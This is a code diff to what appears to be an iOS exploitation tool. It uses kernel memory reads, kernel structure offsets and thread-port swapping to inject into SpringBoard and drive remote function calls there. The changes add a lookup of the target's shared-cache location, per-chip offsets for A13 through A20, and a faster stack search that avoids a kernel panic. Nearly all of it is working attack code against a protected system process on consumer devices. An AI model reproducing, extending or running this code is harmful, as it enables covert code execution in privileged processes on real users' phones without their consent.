@@ -52,6 +52,7 @@ static void L(NSString *f, ...) { va_list ap; va_start(ap, f); NSString *s = [[N
 
 #define USTRIP 0x7fffffffffull
 // Kernel structure offsets. All of them are set on the device (inj_discover) before the first store.
+extern const void *_dyld_get_shared_cache_range(size_t *length);
 typedef struct {
     uint32_t o_task_proc;           // proc = task - o_task_proc
     uint32_t i_task_threads;        // task: queue head of its threads (pointers to thread bases, ends at the head address)
@@ -289,7 +290,12 @@ static int swap_ports_held(uint64_t tro, uint32_t mask, mach_port_t port, uint32
     // On most kernels the helper thread also stands three words before it; 27.0.1 on A16 keeps something else there,
     // so that word decides only when the four others match in more than one place.
     int lowest = 0x4000; static int seen; if (!seen) { NSInteger v = [NSUserDefaults.standardUserDefaults integerForKey:@"swapDepth"]; if (v >= 0x18 && v <= 0x4000 - 0x48 && !(v & 7)) seen = (int)v; }       // the same call sleeps at the same depth: where the last one was found is read first
-    if (!e && seen && !kr(ks + seen - 0x18, pg + seen - 0x18, 0x60)) { uint64_t *q = (uint64_t *)(pg + seen); if (q[0] == D_tro && q[2] == mask && q[7] == g_D && q[8] == H && q[-3] == H) slot = ks + seen; }
+    // Four neighbours are enough at a depth that is known: without that, 27.0.1 on A16 and A17 read the whole stack every
+    // time, 4 s with the lock held. An app that goes to the background in that time freezes the phone: runningboardd sets
+    // its role, which takes the task lock and then the mutex of every thread, the dummy's too (panic of 31 Dec 2026).
+    const int depths[2] = { seen, 0x39e8 };       // (0x39e8: 27.0.1, before a first scan)
+    for (int i = 0; i < 2 && !e && !slot; i++) { int o = depths[i]; if (!o || (i && o == seen) || kr(ks + o - 0x18, pg + o - 0x18, 0x60)) continue;
+        uint64_t *q = (uint64_t *)(pg + o); if (q[0] == D_tro && q[2] == mask && q[7] == g_D && q[8] == H) slot = ks + o; }
     for (int at = 0x4000 - 0x200; !e && at >= 0 && !slot; at -= 0x200) { if (kr(ks + at, pg + at, 0x200)) break; lowest = at;
         for (int o = lowest + 0x18; o + 0x48 <= 0x4000; o += 8) { uint64_t *q = (uint64_t *)(pg + o);
             if (q[0] == D_tro && q[2] == mask && q[7] == g_D && q[8] == H && q[-3] == H) slot = ks + o; } }
@@ -364,14 +370,14 @@ static NSArray *target_services(void) {
 // it with the kernel swap. A service port is an accepted kind of exception port.
 static int excport_setup(uint64_t tro) {
     Pump *p = &g_pumpA; uint64_t t; uint32_t *o = pump_scratch(p, 64, &t); memset(o, 0, 64); extern mach_port_t mach_task_self_;
-    pump_call(p, pump_fn("memcpy"), 3, t + 48, (uint64_t)&mach_task_self_, 4ull); uint64_t self = o[12]; CHECK(self, "task port name of the target");
+    pump_call(p, pump_fn("memcpy"), 3, t + 48, inj_there((uint64_t)&mach_task_self_), 4ull); uint64_t self = o[12]; CHECK(self, "task port name of the target");
     if (g_inj_local) {
         uint32_t k1 = (uint32_t)pump_call(p, pump_fn("mach_port_allocate"), 3, self, 1ull, t + 32); uint64_t name = o[8];
         uint32_t k2 = (uint32_t)pump_call(p, pump_fn("mach_port_insert_right"), 4, self, name, name, 20ull);
         uint32_t k3 = (uint32_t)pump_call(p, pump_fn("thread_set_exception_ports"), 5, g_inj_main_thread_port, 2ull, name, 0x80000002ull, 6ull);
         CHECK(!k1 && !k2 && !k3 && name, "local exception port (0x%x 0x%x 0x%x)", k1, k2, k3); g_inj_excname = name; return 0;
     }
-    pump_call(p, pump_fn("memcpy"), 3, t + 52, (uint64_t)&bootstrap_port, 4ull); uint64_t bp = o[13]; CHECK(bp, "bootstrap port of the target");
+    pump_call(p, pump_fn("memcpy"), 3, t + 52, inj_there((uint64_t)&bootstrap_port), 4ull); uint64_t bp = o[13]; CHECK(bp, "bootstrap port of the target");
     NSArray *names = target_services(); CHECK(names.count, "list of SpringBoard's Mach services");
     mach_port_t here = MACH_PORT_NULL; uint64_t name = 0; int allowed = 0, active = 0, other = 0; NSString *svc = nil;
     // an earlier run of this app may have set the port up in this same SpringBoard: its name there is on file
@@ -575,6 +581,17 @@ static int bootstrap_main(void) {
     SBT = fc_strip(q[1]); CHECK(kp_ok(SBT) && SBT > O->o_task_proc, "owner of SpringBoard's port space (0x%llx)", SBT); char nm[0x18] = {0}; kr(SBT - O->o_task_proc + O->i_proc_name, nm, 0x18); nm[15] = 0;
     CHECK(!strcmp(nm, "SpringBoard"), "receiver of the service is \"%s\"", nm);
     }
+    // Where the target has the system libraries: task -> shared region {.., base +0x38, first mapping +0x40}. The field is
+    // checked on this app's own task first (its region must begin where this app's shared cache does).
+    if (g_target) {
+        // 0x408 on A13 and A14 / M1, 0x428 from A15 on (14 kernels looked at, A13 ... A20 and M5)
+        uint32_t fam = 0; size_t ml = sizeof fam; sysctlbyname("hw.cpufamily", &fam, &ml, NULL, 0); int old = fam == 0x462504d2 || fam == 0x1b588bb3;
+        size_t cl = 0; uint64_t own = (uint64_t)_dyld_get_shared_cache_range(&cl), at = old ? 0x408 : 0x428, r[2] = {0}, t[2] = {0};
+        uint64_t R = fc_strip(k64(g_task + at)), Q = 0; inj_delta = 0;
+        if (kp_ok(R) && !kr(R + 0x38, r, 16) && r[0] + r[1] == own) { Q = fc_strip(k64(SBT + at)); if (kp_ok(Q) && ((Q ^ R) & 0x00ffffffffffffffull) && !kr(Q + 0x38, t, 16)) inj_delta = (int64_t)(t[0] + t[1] - own); }
+        else { L(@"[INJ] shared region field not as expected (0x%llx: 0x%llx 0x%llx, cache 0x%llx)", R, r[0], r[1], own); }
+        CHECK(!(inj_delta & 0x3fff) && inj_delta < 0x100000000ll && inj_delta > -0x100000000ll, "shared region of the target (0x%llx 0x%llx)", t[0], t[1]);
+        L(@"[INJ] system libraries of the target: %s (difference %lld MB)", !Q ? "not known, taken as the same" : inj_delta ? "at another address" : "at the same address", inj_delta >> 20); }
     {   // the thread-port lookup, proven on the main thread before it is trusted (nothing is read through its result here)
         thread_act_array_t acts; mach_msg_type_number_t na = 0; CHECK(task_threads(mach_task_self(), &acts, &na) == KERN_SUCCESS && na, "task_threads");
         uint64_t viaport = thread_of_port(acts[0]);
@@ -785,7 +802,7 @@ static int app_channel_rest(void) {
     CHECK(pump_call(&g_pumpB, pump_fn("getpid"), 0) == g_inj_sbpid && (uint32_t)pump_call(&g_pumpB, pump_fn("pthread_main_np"), 0) == 0, "second pump");
     g_inj_main_thread_port = (uint32_t)pump_call(p, pump_fn("mach_thread_self"), 0);
     uint64_t t; uint32_t *o = pump_scratch(p, 64, &t); memset(o, 0, 64); extern mach_port_t mach_task_self_;
-    pump_call(p, pump_fn("memcpy"), 3, t + 48, (uint64_t)&mach_task_self_, 4ull); uint64_t self = o[12]; CHECK(self, "task port name of the target");
+    pump_call(p, pump_fn("memcpy"), 3, t + 48, inj_there((uint64_t)&mach_task_self_), 4ull); uint64_t self = o[12]; CHECK(self, "task port name of the target");
     // the ports of this app that armed threads still carry for memory faults go away: those are the task's from now on
     uint32_t kt = (uint32_t)pump_call(p, pump_fn("task_threads"), 3, self, t, t + 16); uint64_t list = *(uint64_t *)o; uint32_t n = o[4]; int back = 0; CHECK(!kt && list && n < 1000, "thread list of the target (0x%x)", kt);
     uint64_t lt; uint32_t *names = pump_scratch(p, n * 4, &lt); pump_call(p, pump_fn("memcpy"), 3, lt, list, (uint64_t)n * 4); uint32_t *copy = malloc(n * 4); memcpy(copy, names, n * 4);
@@ -817,6 +834,9 @@ int inject_target_phase2(void) {
     int got = 0; for (int i = 0; i < TURNS && !got; i++) { got = !exc_recv(g_E1, &g_cur, sizeof g_cur, 3000); if (!got && i % 10 == 9) L(@"[INJ] ... waiting, %.0f s", CFAbsoluteTimeGetCurrent() - tw0); }
     CHECK(got, "no exception from the target: it was not opened, or it had ended");
     L(@"[INJ] exception %d code 0x%llx from the target, pc 0x%llx, state flags 0x%x", g_cur.exc, g_cur.code[0], g_cur.st.pc & USTRIP, g_cur.st.flags);
+    // Is the system library at the same address in the target as here? A sleeping thread stands right behind an svc (d4001001) - seen in this app's own copy (#66).
+    { uint64_t pc = inj_here(g_cur.st.pc & USTRIP); uint32_t ins[2] = {0}; vm_size_t got2 = 0; vm_read_overwrite(mach_task_self(), pc - 4, 8, (vm_address_t)ins, &got2);
+      Dl_info di = {0}; dladdr((void *)pc, &di); L(@"[INJ] own copy at that pc: %08x %08x, %s in %s; own getpid 0x%llx", ins[0], ins[1], di.dli_sname ?: "?", di.dli_fname ?: "?", pump_sym("getpid")); }
     g_orig = g_cur.st;
     if (g_cur.exc != EXC_GUARD || (int)(g_cur.st.flags & 1) != g_nopac) { int e = slow_reply(&g_orig);
         CHECK(0, "unexpected exception, or the target is %s (thread sent back unchanged: %d)", g_nopac ? "an arm64e process - run without nopac" : "an arm64 process - run with nopac", e); }
